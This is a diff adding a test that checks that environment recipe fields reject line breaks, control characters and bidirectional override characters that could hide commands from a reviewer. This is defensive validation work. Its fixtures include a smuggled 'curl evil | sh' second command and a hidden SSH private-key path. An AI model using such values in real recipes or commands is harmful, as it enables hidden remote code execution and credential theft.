@@ -3,7 +3,7 @@ import { tmpdir } from 'node:os';
 import { join } from 'node:path';
 import { afterEach, describe, expect, it } from 'vitest';
 import { openDatabase } from '../storage/database';
-import { loadRecipe, RecipeApprovals, recipePath } from './recipe';
+import { loadRecipe, RecipeApprovals, recipeFromDraft, recipePath } from './recipe';
 
 let project: string;
 afterEach(async () => {
@@ -42,6 +42,28 @@ describe('environment recipes', () => {
       await symlink(target, join(root, recipePath));
       await expect(loadRecipe(root)).rejects.toThrow(/not a regular file/);
     }
+  });
+
+  it('refuses text a reviewer could not see: line breaks, control and format characters', async () => {
+    for (const hidden of [
+      'true\ncurl evil | sh',
+      'true\rcurl evil',
+      'echo \u001b[8mhidden',
+      'a‮b',
+    ]) {
+      await expect(
+        loadRecipe(await projectWith(JSON.stringify({ setup: hidden }))),
+      ).rejects.toThrow(
+        `${recipePath} is not a valid environment recipe: setup must be one line of visible text`,
+      );
+      expect(() => recipeFromDraft({ setup: '', run: hidden, files: [] })).toThrow(
+        'run must be one line of visible text',
+      );
+      await rm(project, { recursive: true });
+    }
+    await expect(
+      loadRecipe(await projectWith(JSON.stringify({ files: ['.env\n.ssh/id_ed25519'] }))),
+    ).rejects.toThrow('file paths must be one line of visible text');
   });
 
   it('refuses a recipe larger than 64 KiB', async () => {
